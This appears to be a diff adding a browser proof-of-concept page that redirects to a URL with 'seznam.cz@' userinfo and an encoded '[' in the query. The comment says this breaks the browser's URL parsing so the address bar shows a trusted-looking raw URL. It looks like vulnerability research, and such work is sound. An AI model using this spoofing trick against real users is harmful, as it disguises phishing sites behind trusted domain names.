@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>page</title></head>
+<body style="font-family:sans-serif;padding:12px">
+<h3>Userinfo fallback PoC</h3>
+<p>Navigating to a userinfo URL whose query breaks RFC2396 parsing (encoded <code>[</code>).</p>
+<script>
+setTimeout(function(){
+  // %5B = '[' → URISyntaxException in Utils.urlToDomain → raw-URL fallback in the bar
+  location.href = 'http://seznam.cz@127.0.0.1:8000/12-addressbar-userinfo-fallback/poc.html?q=%5B';
+}, 1000);
+</script>
+</body></html>
